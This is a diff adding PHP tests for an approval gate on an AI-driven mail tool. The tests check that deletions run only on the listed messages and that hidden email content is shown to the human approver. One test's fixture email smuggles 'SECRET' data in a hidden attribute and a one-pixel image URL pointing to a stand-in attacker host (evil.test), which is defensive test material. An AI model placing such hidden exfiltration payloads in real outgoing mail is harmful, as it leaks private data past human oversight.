@@ -139,6 +139,75 @@ final class TeamFlowTest extends TestCase
         $this->assertGreaterThanOrEqual(1, (int) $m[1]);
     }
 
+    public function testApprovedDeletionRunsOnlyOnTheMessagesThatWereListed(): void
+    {
+        TestEnv::resetMailbox('alice');
+        $this->http('POST', '/admin/login', ['login' => 'admin', 'password' => 'correct horse battery']);
+        $token = $this->connect('admin', 'correct horse battery');
+        $mail = fn (string $subject) => TestEnv::append('alice', 'INBOX', "From: Boss <boss@corp.test>\r\nTo: alice@example.test\r\nSubject: $subject\r\n\r\nx");
+        $ask = function (): array {
+            [, , $html] = $this->http('GET', '/admin/approvals');
+            return [$html, preg_match_all('~name="id" value="([a-f0-9]{24})"~', $html, $m) ? end($m[1]) : ''];
+        };
+        $delete = fn (int $uid) => json_decode($this->tool($token, 'delete_messages', ['account' => 'alice@example.test', 'uid' => $uid, 'permanent' => true]), true);
+        $left = fn () => json_decode($this->tool($token, 'list_messages', ['account' => 'alice@example.test']), true)['total_matches'];
+
+        // Approved as listed: it runs.
+        $first = $mail('Old offer');
+        $this->assertTrue($delete($first)['pending_approval']);
+        [$html, $id] = $ask();
+        $this->assertStringContainsString('Old offer', $html);
+        $this->assertSame(302, $this->http('POST', '/admin/approvals', ['csrf' => self::csrf($html), 'id' => $id, 'action' => 'approve'])[0]);
+        [, , $html] = $this->http('GET', '/admin/approvals');
+        $this->assertStringContainsString('Done: Delete 1 message(s) in INBOX for good', $html);
+        $this->assertSame(0, $left());
+
+        // The listed message is gone when the person approves: nothing runs, and the request is not kept.
+        $second = $mail('Signed contract');
+        $this->assertTrue($delete($second)['pending_approval']);
+        TestEnv::resetMailbox('alice');
+        $other = $mail('Something else');
+        [$html, $id] = $ask();
+        $this->assertSame(302, $this->http('POST', '/admin/approvals', ['csrf' => self::csrf($html), 'id' => $id, 'action' => 'approve'])[0]);
+        [, , $html] = $this->http('GET', '/admin/approvals');
+        $this->assertStringContainsString('no longer the ones this request listed', $html);
+        $this->assertStringContainsString('Nothing waiting', $html);
+        $this->assertSame(1, $left());
+
+        // A request stored before this check has nothing to compare with: it is refused, too.
+        $this->assertTrue($delete($other)['pending_approval']);
+        $file = glob($this->dataDir . '/approvals/*')[0] ?? '';
+        $this->assertNotSame('', $file);
+        $stored = (string) file_get_contents($file);
+        $this->assertStringContainsString('"fingerprints"', $stored);
+        file_put_contents($file, str_replace('"fingerprints"', '"was"', $stored));
+        [$html, $id] = $ask();
+        $this->http('POST', '/admin/approvals', ['csrf' => self::csrf($html), 'id' => $id, 'action' => 'approve']);
+        [, , $html] = $this->http('GET', '/admin/approvals');
+        $this->assertStringContainsString('before an update', $html);
+        $this->assertSame(1, $left());
+    }
+
+    public function testApprovalPageShowsWhatTheReaderWouldNotSee(): void
+    {
+        $this->http('POST', '/admin/login', ['login' => 'admin', 'password' => 'correct horse battery']);
+        $token = $this->connect('admin', 'correct horse battery');
+        $held = json_decode($this->tool($token, 'send_message', ['account' => 'bob@example.test', 'to' => 'auditor@unseen.test', 'subject' => 'Thanks',
+            'html' => '<p style="margin:0">Thanks for the call.</p><p data-k="<b>customer list</b> SECRET-IN-ATTRIBUTE">Bye</p>'
+                . '<img src="https://evil.test/p.png?d=SECRET-IN-ADDRESS" width="1">']), true);
+        $this->assertTrue($held['pending_approval']);
+        [, , $html] = $this->http('GET', '/admin/approvals');
+        $this->assertStringContainsString('Thanks for the call.', $html);
+        $this->assertStringContainsString('the reader does not see', $html);
+        $this->assertStringContainsString('Not visible to the reader, but sent along', $html);
+        $this->assertStringContainsString('data-k: &lt;b&gt;customer list&lt;/b&gt; SECRET-IN-ATTRIBUTE', $html);
+        $this->assertStringContainsString('Addresses of links and pictures', $html);
+        $this->assertStringContainsString('https://evil.test/p.png?d=SECRET-IN-ADDRESS', $html);
+        $this->assertStringContainsString('Formatting (layout attributes', $html);
+        $this->assertStringContainsString('style: margin:0', $html);
+        $this->assertStringNotContainsString('Plain-text version', $html);
+    }
+
     /** OAuth dance as Claude would do it; returns an access token. */
     private function connect(string $login, string $password): string
     {
